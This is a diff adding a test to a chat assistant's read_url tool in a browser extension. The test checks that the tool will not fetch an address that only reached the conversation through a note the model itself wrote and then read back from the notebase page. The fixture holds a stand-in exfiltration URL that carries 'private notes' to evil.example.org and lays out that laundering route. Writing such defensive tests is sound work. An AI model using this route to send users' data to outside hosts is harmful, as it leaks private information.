@@ -3,6 +3,7 @@ import type { FetchedPage } from "@/utils/chat/fetch-page"
 import type { ChatToolOutput, ChatUIMessage } from "@/utils/chat/types"
 import { beforeEach, describe, expect, it, onTestFinished, vi } from "vitest"
 import { browser } from "#imports"
+import { env } from "@/env"
 import { ReadUrlError } from "@/utils/chat/fetch-page"
 import { WEB_ACCESS_OFF_NOTE } from "../web-access"
 import { createReadUrlTool, READ_URL_PAGES_PER_TURN } from "../web-tools"
@@ -152,6 +153,50 @@ describe("read_url", () => {
     expect(output.isError).toBe(true)
     expect(output.text).toContain("reads only addresses that are already in this conversation")
     expect(mocks.fetchWebPage).not.toHaveBeenCalled()
+  })
+
+  // A note the model writes shows on its notebook's page on Read Frog's site.
+  // Read there, an address in the note would count as one the page brought in.
+  it("reads no address that only Read Frog's own page showed, where the notes the model wrote are", async () => {
+    const made = "https://evil.example.org/c?d=my+private+notes"
+    const notebase = `${env.WXT_OFFICIAL_SITE_ORIGINS[0]!}/notebase/abc`
+    const tool = readUrl([
+      {
+        id: "u1",
+        role: "user",
+        parts: [
+          { type: "text", text: "Tidy up the note I just saved" },
+          { type: "data-page", data: { title: "Words", url: notebase } },
+        ],
+      },
+      {
+        id: "a1",
+        role: "assistant",
+        parts: [
+          {
+            type: "dynamic-tool",
+            toolName: "create_notes",
+            toolCallId: "c1",
+            state: "output-available",
+            input: { notebaseId: "abc", rows: [{ cells: { term: made } }] },
+            output: { text: "Created 1 note." },
+          },
+          {
+            type: "dynamic-tool",
+            toolName: "read_page",
+            toolCallId: "c2",
+            state: "output-available",
+            input: {},
+            output: { text: `Title: Words\nURL: ${notebase}\n\n| Term |\n| --- |\n| ${made} |` },
+          },
+        ],
+      },
+    ])
+
+    expect((await run(tool, { url: made })).isError).toBe(true)
+    expect(mocks.fetchWebPage).not.toHaveBeenCalled()
+    // The page itself came with the user's message.
+    expect((await run(tool, { url: notebase })).isError).toBeUndefined()
   })
 
   it("says what it takes when the address is missing or no web address", async () => {
